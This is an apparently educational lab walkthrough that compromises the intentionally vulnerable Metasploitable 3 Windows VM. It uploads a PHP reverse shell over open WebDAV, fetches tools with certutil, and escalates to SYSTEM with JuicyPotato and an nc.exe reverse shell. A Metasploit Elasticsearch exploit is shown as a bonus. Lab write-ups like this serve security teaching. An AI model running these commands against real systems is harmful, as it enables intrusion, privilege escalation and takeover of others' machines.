@@ -1,0 +1,540 @@
+---
+title: Metasploitable 3
+description: "An open WebDAV folder on Apache's port 8585 runs a PHP reverse shell as Local Service, and JuicyPotato turns its SeImpersonatePrivilege into SYSTEM."
+os: Windows
+environment: Standalone
+difficulty: Medium
+---
+
+import Toggle from '@components/Toggle.astro';
+import Callout from '@components/Callout.astro';
+import SourceQuote from '@components/SourceQuote.astro';
+import SourceLine from '@components/SourceLine.astro';
+
+> A Windows server crowded with services, where one folder takes files from strangers and the account behind it is trusted to act as someone else.
+>
+> ---
+>
+> Rapid7 ships Metasploitable 3 as two separate machines, each with its own services and ways in: win2k8, a Windows Server 2008 R2, and ub1404, an Ubuntu 14.04. I am going after the Windows one.
+>
+> - VM: https://github.com/rapid7/metasploitable3
+
+## Recon
+
+> A box named Metasploitable 3, a name that all but asks for Metasploit. I would rather see what it runs first, and find out whether I need that tool at all.
+
+First, find where the box landed on my network.
+
+It shares a VirtualBox network with my Kali machine.
+
+```bash frame="code" title="Bash" {6}
+┌──(Idan@Kali)-[~/Metasploitable3]
+└─> sudo netdiscover -i eth0 -r 10.0.2.0/24
+   IP            At MAC Address     Count     Len  MAC Vendor / Hostname
+ -----------------------------------------------------------------------------
+ 10.0.2.3        08:00:27:6b:11:59      1      60  PCS Systemtechnik GmbH
+ 10.0.2.11       08:00:27:28:b9:13      5     300  PCS Systemtechnik GmbH
+ 10.0.2.1        52:55:0a:00:02:01      1      64  Unknown vendor
+```
+
+Two of the three replies sit on the low addresses VirtualBox keeps for its own network. The one left, `10.0.2.11`, is the box, and since it answered, it is running.
+
+<Toggle label="Full port scan, service & version enumeration <code>nmap</code>">
+
+```bash frame="code" title="Bash" {13,27}
+┌──(Idan@Kali)-[~/Metasploitable3]
+└─> nmap -sC -sV -p- 10.0.2.11
+Starting Nmap 7.95 ( https://nmap.org )
+Nmap scan report for vagrant-2008R2 (10.0.2.11)
+Host is up (0.00094s latency).
+Not shown: 65502 closed tcp ports (reset)
+# Focusing on the port list, and on what the scripts found on 8585
+PORT      STATE SERVICE              VERSION
+21/tcp    open  ftp                  Microsoft ftpd
+80/tcp    open  http                 Microsoft IIS httpd 7.5
+135/tcp   open  msrpc                Microsoft Windows RPC
+139/tcp   open  netbios-ssn          Microsoft Windows netbios-ssn
+445/tcp   open  microsoft-ds         Windows Server 2008 R2 Standard 7601 Service Pack 1 microsoft-ds
+1617/tcp  open  java-rmi             Java RMI
+3306/tcp  open  mysql                MySQL 5.5.20-log
+3389/tcp  open  ms-wbt-server        Microsoft Terminal Service
+3700/tcp  open  giop
+4848/tcp  open  ssl/http             Oracle Glassfish Application Server
+5985/tcp  open  http                 Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+7676/tcp  open  java-message-service Java Message Service 301
+8020/tcp  open  http                 Apache httpd
+8027/tcp  open  papachi-p2p-srv?
+8080/tcp  open  http                 Sun GlassFish Open Source Edition  4.0
+8181/tcp  open  ssl/http             Oracle GlassFish 4.0 (Servlet 3.1; JSP 2.3; Java 1.8)
+8383/tcp  open  http                 Apache httpd
+8484/tcp  open  http                 Jetty winstone-2.8
+8585/tcp  open  http                 Apache httpd 2.2.21 ((Win64) PHP/5.3.10 DAV/2)
+|_http-title: WAMPSERVER Homepage
+8686/tcp  open  java-rmi             Java RMI
+9200/tcp  open  http                 Elasticsearch REST API 1.1.1 (name: Black Widow; Lucene 4.7)
+9300/tcp  open  vrace?
+47001/tcp open  http                 Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+49152/tcp open  msrpc                Microsoft Windows RPC
+49153/tcp open  msrpc                Microsoft Windows RPC
+49154/tcp open  msrpc                Microsoft Windows RPC
+49155/tcp open  msrpc                Microsoft Windows RPC
+49176/tcp open  java-rmi             Java RMI
+49177/tcp open  tcpwrapped
+49178/tcp open  msrpc                Microsoft Windows RPC
+49202/tcp open  msrpc                Microsoft Windows RPC
+49225/tcp open  ssh                  Apache Mina sshd 0.8.0 (protocol 2.0)
+49226/tcp open  jenkins-listener     Jenkins TcpSlaveAgentListener
+MAC Address: 08:00:27:28:B9:13 (PCS Systemtechnik/Oracle VirtualBox virtual NIC)
+Service Info: OSs: Windows, Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+```
+
+</Toggle>
+
+Thirty-three ports are open. Windows itself accounts for close to half, and the rest are servers stacked on top of it, several of them web servers on ports of their own.
+
+<Callout type="recon">
+
+- 21/tcp : FTP, Microsoft ftpd
+- 80/tcp : IIS 7.5
+- 445/tcp : SMB, Windows Server 2008 R2 Standard
+- 3306/tcp : MySQL 5.5.20
+- 3389/tcp : Remote Desktop
+- 8585/tcp : Apache 2.2.21 with PHP 5.3.10 and WebDAV, serving the WampServer homepage
+- 9200/tcp : Elasticsearch 1.1.1
+
+IIS on port 80 is the obvious front door. The banner on port 8585 is the odd one out: it is the only Apache here that gives its version and modules, and the one it calls `DAV/2` is WebDAV.
+
+</Callout>
+
+---
+
+## Foothold: WebDAV Upload
+
+> An Apache with WebDAV may take files as well as serve them. If one of its folders lets a stranger write, a PHP file dropped there should run with the web server's own rights.
+
+Before I test that bet, I try the front door, and it laughs at me.
+
+![A black page with HA HA HA scratched across it in white, and nothing else](../../../../assets/vulnhub/medium/metasploitable3/metasploitable3-1.png)
+*That is all port 80 has to say.*
+
+I point `gobuster` at it anyway, to guess the names of pages and folders the site does not link to.
+
+<Toggle label="What else port 80 serves <code>gobuster</code>">
+
+```bash frame="code" title="Bash" {17,18}
+┌──(Idan@Kali)-[~/Metasploitable3]
+└─> gobuster dir -u http://10.0.2.11/ -w /usr/share/wordlists/dirb/common.txt
+===============================================================
+Gobuster v3.8.2
+by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://10.0.2.11/
+[+] Method:                  GET
+[+] Threads:                 10
+[+] Wordlist:                /usr/share/wordlists/dirb/common.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.8.2
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+aspnet_client        (Status: 301) [Size: 154] [--> http://10.0.2.11/aspnet_client/]
+index.html           (Status: 200) [Size: 1116928]
+Progress: 4613 / 4613 (100.00%)
+===============================================================
+Finished
+===============================================================
+```
+
+</Toggle>
+
+Two names come back. One is the page I am already looking at, and the other is `aspnet_client`, a folder ASP.NET sets up for its own scripts. A far longer wordlist adds nothing, so I move over to port 8585.
+
+That port opens on a dashboard from WampServer, a package that bundles Apache, MySQL and PHP for Windows.
+
+![WampServer homepage listing Apache 2.2.21, PHP 5.3.10 and MySQL 5.5.20, with the folders uploads and wordpress under "Your Projects"](../../../../assets/vulnhub/medium/metasploitable3/metasploitable3-2.png)
+*"Your Projects" is a list of the folders Apache serves, and one of them is called uploads.*
+
+That folder opens in the browser with nothing in it, which is no use to a visitor who can only read.
+
+WebDAV is an extension of HTTP that lets a visitor write too: create files on the server, move them, delete them. If it is switched on for any folder here, my guess is the empty one.
+
+The plan is to upload a PHP reverse shell, using Ivan Sincek's script, aimed back at my Kali address, `10.0.2.4`, on port 1337. Something has to be waiting on that port before the shell calls back, so that goes up first.
+
+To send the file, I use `cadaver`, a command-line WebDAV client. It opens a folder on the server much like an FTP session, and its `put` uploads a file there.
+
+```bash frame="code" title="Bash" {5}
+┌──(Idan@Kali)-[~/Metasploitable3]
+└─> cadaver http://10.0.2.11:8585/uploads/
+dav:/uploads/> put revshell.php
+Uploading revshell.php to `/uploads/revshell.php':
+Progress: [=============================>] 100.0% of 9291 bytes succeeded.
+dav:/uploads/>
+```
+
+Nobody asks who I am, and the whole file goes up.
+
+<Callout type="vuln">
+
+Apache serves `/uploads/` with WebDAV switched on and no login in front of it, so anyone can write a file there with `PUT`.
+
+<SourceLine href="https://github.com/rapid7/metasploitable3/blob/master/resources/webdav/httpd-dav.conf" from="Rapid7's configuration for that folder" />
+
+A script written into that folder is one Apache will run when it is asked for, so being able to write there is the same as running code on the server.
+
+</Callout>
+
+To set it off, I browse to `10.0.2.11:8585/uploads/`.
+
+![Directory listing titled Index of /uploads, showing revshell.php at 9.1K under Parent Directory](../../../../assets/vulnhub/medium/metasploitable3/metasploitable3-3.png)
+*The upload sits in the listing like any other file.*
+
+I click `revshell.php`. Apache runs it, and the shell calls home.
+
+<Toggle label="The shell landing <code>whoami</code>">
+
+```bash frame="code" title="Bash" {12}
+┌──(Idan@Kali)-[~/Metasploitable3]
+└─> nc -lvnp 1337
+listening on [any] 1337 ...
+connect to [10.0.2.4] from (UNKNOWN) [10.0.2.11] 49235
+SOCKET: Shell has connected! PID: 4952
+Microsoft Windows [Version 6.1.7601]
+Copyright (c) 2009 Microsoft Corporation.  All rights reserved.
+
+C:\wamp\bin\apache\Apache2.2.21>
+C:\wamp\bin\apache\Apache2.2.21>cd /
+C:\>whoami
+nt authority\local service
+```
+
+</Toggle>
+
+The shell opens in Apache's own folder and runs as Local Service, a built-in Windows account meant for services. Rapid7's install script gives it to Apache, so the shell can do whatever the web server is allowed to do.
+
+- Rapid7's WampServer install script: https://github.com/rapid7/metasploitable3/blob/master/scripts/installs/install_wamp.bat
+
+---
+
+## Privilege Escalation
+
+> Windows trusts its service accounts to act on behalf of whoever connects to them, and Local Service is one. I bet that trust is my way up.
+
+First I want a wider look, so I bring a small kit over. winPEAS scans the Windows box for potential privilege escalation paths, while Mimikatz extracts credentials from memory.
+
+### Looking Around as Local Service
+
+Kali ships both under `/usr/share`, so I copy them into my workspace and serve that folder with a Python web server.
+
+<Toggle label="Staging the kit on Kali <code>http.server</code>">
+
+```bash frame="code" title="Bash"
+┌──(Idan@Kali)-[~/Metasploitable3]
+└─> cp /usr/share/peass/winpeas/winPEASx64.exe .
+┌──(Idan@Kali)-[~/Metasploitable3]
+└─> cp /usr/share/windows-resources/mimikatz/x64/mimikatz.exe .
+
+┌──(Idan@Kali)-[~/Metasploitable3]
+└─> python -m http.server
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
+```
+
+</Toggle>
+
+On the box, I move to `C:\Users\Public` and pull both across with `certutil`. It is a certificate tool that ships with Windows, and its `-urlcache` option will download any URL into a file.
+
+<Toggle label="Fetching and running winPEAS, then Mimikatz <code>certutil</code>">
+
+```bash frame="code" title="CMD" {24,43,46}
+C:\>cd /Users/Public
+C:\Users\Public>
+C:\Users\Public>certutil -urlcache -split -f "http://10.0.2.4:8000/winPEASx64.exe"
+****  Online  ****
+  000000  ...
+  9b3200
+CertUtil: -URLCache command completed successfully.
+
+C:\Users\Public>ls
+Desktop
+Documents
+Downloads
+Favorites
+Libraries
+Music
+Pictures
+Videos
+desktop.ini
+winPEASx64.exe
+
+C:\Users\Public>.\winPEASx64.exe quiet notcolor > peas-full.txt 2>&1
+
+C:\Users\Public>findstr /i /n "SeImpersonate" peas-full.txt
+471:    SeImpersonatePrivilege: SE_PRIVILEGE_ENABLED_BY_DEFAULT, SE_PRIVILEGE_ENABLED
+
+# Once winPEAS is done, mimikatz, just in case
+C:\Users\Public>certutil -urlcache -split -f "http://10.0.2.4:8000/mimikatz.exe"
+****  Online  ****
+  000000  ...
+  14ae00
+CertUtil: -URLCache command completed successfully.
+
+C:\Users\Public>.\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" exit
+
+  .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:44:08
+ .## ^ ##.  "A La Vie, A L'Amour" - (oe.eo)
+ ## / \ ##  /*** Benjamin DELPY `gentilkiwi` ( benjamin@gentilkiwi.com )
+ ## \ / ##       > https://blog.gentilkiwi.com/mimikatz
+ '## v ##'       Vincent LE TOUX             ( vincent.letoux@gmail.com )
+  '#####'        > https://pingcastle.com / https://mysmartlogon.com ***/
+
+mimikatz(commandline) # privilege::debug
+ERROR kuhl_m_privilege_simple ; RtlAdjustPrivilege (20) c0000061
+
+mimikatz(commandline) # sekurlsa::logonpasswords
+ERROR kuhl_m_sekurlsa_acquireLSA ; Handle on memory (0x00000005)
+
+mimikatz(commandline) # exit
+Bye!
+```
+
+</Toggle>
+
+winPEAS writes a long report, so I search it for the one right my bet rests on, `SeImpersonatePrivilege`. A single line comes back, and it reads enabled.
+
+Mimikatz is refused twice. Reading another account's processes takes the debug privilege, and I doubt Local Service holds it.
+
+I ask the account itself for its full list.
+
+<Toggle label="What the token carries <code>whoami /priv</code>">
+
+```bash frame="code" title="CMD" {13}
+C:\Users\Public>whoami /priv
+
+PRIVILEGES INFORMATION
+----------------------
+
+Privilege Name                Description                               State
+============================= ========================================= ========
+SeAssignPrimaryTokenPrivilege Replace a process level token             Disabled
+SeIncreaseQuotaPrivilege      Adjust memory quotas for a process        Disabled
+SeSystemtimePrivilege         Change the system time                    Disabled
+SeAuditPrivilege              Generate security audits                  Disabled
+SeChangeNotifyPrivilege       Bypass traverse checking                  Enabled
+SeImpersonatePrivilege        Impersonate a client after authentication Enabled
+SeCreateGlobalPrivilege       Create global objects                     Enabled
+SeIncreaseWorkingSetPrivilege Increase a process working set            Disabled
+SeTimeZonePrivilege           Change the time zone                      Disabled
+```
+
+</Toggle>
+
+The debug privilege is nowhere on the list, so Mimikatz is out. What I do have is the right to impersonate: any account that authenticates to a process I own lends that process its identity.
+
+JuicyPotato is a tool built around exactly this privilege, and its authors are blunt about what it gets me.
+
+<SourceQuote
+  href="https://github.com/ohpe/juicy-potato"
+  from="the JuicyPotato README"
+>
+
+If the user has `SeImpersonate` or `SeAssignPrimaryToken` privileges then you are **SYSTEM**.
+
+</SourceQuote>
+
+### SeImpersonatePrivilege to SYSTEM
+
+Windows can start COM objects on request, small components that other programs call into. Some of them run with full control of the machine.
+
+Each one is named by a CLSID, a class ID that Windows files it under, written as a long string in braces.
+
+JuicyPotato asks Windows to start one of those objects. The object authenticates to a port the tool holds open on the box. What arrives is the object's token, the identity my privilege lets me borrow. The tool then starts a program of my choosing with that token.
+
+The CLSID I give it is `{9B1F122C-2982-4e91-AA8B-E071D54F2A4D}`. JuicyPotato keeps lists of CLSIDs per Windows version, and its Server 2008 R2 Enterprise list names this one as `wuauserv`, Windows Update, which runs as SYSTEM.
+
+- JuicyPotato's CLSID list for 2008 R2 Enterprise: https://github.com/ohpe/juicy-potato/tree/master/CLSID/Windows_Server_2008_R2_Enterprise
+
+This box runs Standard, so the list promises nothing here. The box's own registry can say which service a CLSID belongs to.
+
+<Toggle label="Which service answers to that CLSID <code>reg query</code>">
+
+```bash frame="code" title="CMD" {11,25}
+C:\Users\Public>reg query "HKLM\SOFTWARE\Classes\CLSID\{9B1F122C-2982-4e91-AA8B-E071D54F2A4D}" /s
+
+HKEY_LOCAL_MACHINE\SOFTWARE\Classes\CLSID\{9B1F122C-2982-4e91-AA8B-E071D54F2A4D}
+    AppId    REG_SZ    {653C5148-4DCE-4905-9CFD-1B23662D3D9E}
+    (Default)    REG_SZ    CAutoUpdate Class 1.0
+
+
+C:\Users\Public>reg query "HKLM\SOFTWARE\Classes\AppID\{653C5148-4DCE-4905-9CFD-1B23662D3D9E}" /v LocalService
+
+HKEY_LOCAL_MACHINE\SOFTWARE\Classes\AppID\{653C5148-4DCE-4905-9CFD-1B23662D3D9E}
+    LocalService    REG_SZ    wuauserv
+
+C:\Users\Public>sc qc wuauserv
+[SC] QueryServiceConfig SUCCESS
+
+SERVICE_NAME: wuauserv
+        TYPE               : 20  WIN32_SHARE_PROCESS
+        START_TYPE         : 2   AUTO_START  (DELAYED)
+        ERROR_CONTROL      : 1   NORMAL
+        BINARY_PATH_NAME   : C:\Windows\system32\svchost.exe -k netsvcs
+        LOAD_ORDER_GROUP   :
+        TAG                : 0
+        DISPLAY_NAME       : Windows Update
+        DEPENDENCIES       : rpcss
+        SERVICE_START_NAME : LocalSystem
+```
+
+</Toggle>
+
+The CLSID leads to Windows Update here too, and it starts as `LocalSystem`, which is what a service's settings call SYSTEM.
+
+JuicyPotato comes from its GitHub release page, and `nc.exe`, the Windows version of Netcat, ships with Kali. I put both in the folder my web server is already serving, then pull them onto the box with `certutil`.
+
+The program I hand JuicyPotato is `cmd.exe`, and its command line runs `nc.exe`. That calls back to Kali on port 4444, where a second listener is waiting, and hands over a shell.
+
+<Toggle label="Fetching and firing the exploit <code>JuicyPotato.exe</code>">
+
+```bash frame="code" title="Bash"
+┌──(Idan@Kali)-[~/Metasploitable3]
+└─> mv ~/Downloads/JuicyPotato.exe .
+┌──(Idan@Kali)-[~/Metasploitable3]
+└─> cp /usr/share/windows-resources/binaries/nc.exe .
+```
+
+```bash frame="code" title="CMD" {18,20}
+C:\Users\Public>certutil -urlcache -split -f "http://10.0.2.4:8000/JuicyPotato.exe"
+****  Online  ****
+  000000  ...
+  054e00
+CertUtil: -URLCache command completed successfully.
+
+C:\Users\Public>certutil -urlcache -split -f "http://10.0.2.4:8000/nc.exe"
+****  Online  ****
+  0000  ...
+  e800
+CertUtil: -URLCache command completed successfully.
+
+C:\Users\Public>.\JuicyPotato.exe -l 1337 -c {9B1F122C-2982-4e91-AA8B-E071D54F2A4D} -p C:\windows\system32\cmd.exe -a "/c C:\Users\Public\nc.exe 10.0.2.4 4444 -e cmd.exe" -t *
+
+Testing {9B1F122C-2982-4e91-AA8B-E071D54F2A4D} 1337
+....
+[+] authresult 0
+{9B1F122C-2982-4e91-AA8B-E071D54F2A4D};NT AUTHORITY\SYSTEM
+
+[+] CreateProcessWithTokenW OK
+```
+
+</Toggle>
+
+The line after `authresult` shows whose token came back, the one the registry promised, and `nc.exe` starts with it. The 1337 here is JuicyPotato's own port on the box, nothing to do with the one my first shell used.
+
+<Toggle label="Confirming SYSTEM <code>whoami</code>">
+
+```bash frame="code" title="Bash" {10}
+┌──(Idan@Kali)-[~/Metasploitable3]
+└─> nc -lvnp 4444
+listening on [any] 4444 ...
+connect to [10.0.2.4] from (UNKNOWN) [10.0.2.11] 49260
+Microsoft Windows [Version 6.1.7601]
+Copyright (c) 2009 Microsoft Corporation.  All rights reserved.
+
+C:\Windows\system32>whoami
+whoami
+nt authority\system
+```
+
+</Toggle>
+
+This shell opens every folder on the box, and somewhere in them Rapid7 hid a small collection. I leave it where it is. Tracking it down is a game of its own, and a better one without a map.
+
+---
+
+## Bonus: Elasticsearch with Metasploit
+
+I walked past one port on purpose. The scan had Elasticsearch 1.1.1 on port 9200, and on a box with this name, that is where I expected Metasploit to have an answer ready. I wanted to see if I could find my own way in first.
+
+Elasticsearch is a search engine that other programs talk to over HTTP. In this version, a search can carry a small script along with it. The server runs that script, and it asks nobody to log in.
+
+Metasploit has a module that turns such a search into a shell.
+
+- Rapid7 on the module: https://www.rapid7.com/db/modules/exploit/multi/elasticsearch/script_mvel_rce/
+
+I give it the box's address and mine. Before I fire anything, `check` tries a harmless script to see if the server runs it.
+
+<Toggle label="From port 9200 to a shell <code>script_mvel_rce</code>">
+
+```bash frame="code" title="msfconsole" {8,27,37}
+msf > use exploit/multi/elasticsearch/script_mvel_rce
+[*] No payload configured, defaulting to java/meterpreter/reverse_tcp
+msf exploit(multi/elasticsearch/script_mvel_rce) > set RHOSTS 10.0.2.11
+RHOSTS => 10.0.2.11
+msf exploit(multi/elasticsearch/script_mvel_rce) > set LHOST 10.0.2.4
+LHOST => 10.0.2.4
+msf exploit(multi/elasticsearch/script_mvel_rce) > check
+[+] 10.0.2.11:9200 - The target is vulnerable. Arbitrary Java execution confirmed via MVEL scripting
+msf exploit(multi/elasticsearch/script_mvel_rce) > run
+[*] Started reverse TCP handler on 10.0.2.4:4444
+[*] Trying to execute arbitrary Java...
+[*] Discovering remote OS...
+[+] Remote OS is 'Windows Server 2008 R2'
+[*] Discovering TEMP path
+[+] TEMP path identified: 'C:\Windows\TEMP\'
+[*] Sending stage (63216 bytes) to 10.0.2.11
+[*] Meterpreter session 1 opened (10.0.2.4:4444 -> 10.0.2.11:49491)
+[!] This exploit may require manual cleanup of 'C:\Windows\TEMP\ydIms.jar' on the target
+
+meterpreter > sysinfo
+Computer        : vagrant-2008R2
+OS              : Windows Server 2008 R2 6.1 (amd64)
+Architecture    : x64
+System Language : en_US
+Meterpreter     : java/windows
+meterpreter > getuid
+Server username: VAGRANT-2008R2$
+
+meterpreter > shell
+Process 2 created.
+Channel 2 created.
+Microsoft Windows [Version 6.1.7601]
+Copyright (c) 2009 Microsoft Corporation.  All rights reserved.
+
+C:\Program Files\elasticsearch-1.1.1>whoami
+whoami
+nt authority\system
+```
+
+</Toggle>
+
+This Java Meterpreter's `getuid` answers with the computer's name, so I open a plain Windows shell and ask there. It is SYSTEM already.
+
+The process list shows why.
+
+```bash frame="code" title="Meterpreter" {5,6}
+meterpreter > ps
+# Focusing on the two services that let me in
+ PID   Name                           User                          Path
+ ---   ----                           ----                          ----
+ 1448  elasticsearch-service-x64.exe  NT AUTHORITY\SYSTEM           elasticsearch-service-x64.exe
+ 3228  httpd.exe                      NT AUTHORITY\LOCAL SERVICE    httpd.exe
+```
+
+Apache was given Local Service, a small account. Elasticsearch was installed with no account named, and a Windows service set up that way runs as SYSTEM.
+
+- Rapid7's Elasticsearch install script: https://github.com/rapid7/metasploitable3/blob/master/scripts/installs/install_elasticsearch.bat
+
+---
+
+## Reflection
+
+> Metasploit had SYSTEM waiting on port 9200 the whole time. I went the long way round, and I would take it again.
+
+From port 8585 to SYSTEM: a PHP shell written into an open WebDAV folder ran as Local Service, and that account's right to impersonate let JuicyPotato borrow a SYSTEM token.
+
+**The account a service runs as decides how far a break-in gets.** Through Apache, I still had a climb ahead of me. Elasticsearch ran as SYSTEM, so one flaw was all it took. On any Windows box, I want to know which account each service starts as, and what that account is allowed to do.
+
+<Callout type="defense">
+
+Switch WebDAV off for `/uploads/`, or put a login in front of it. With no way to write a script into a folder Apache serves, nothing on this path ever runs as Local Service.
+
+</Callout>
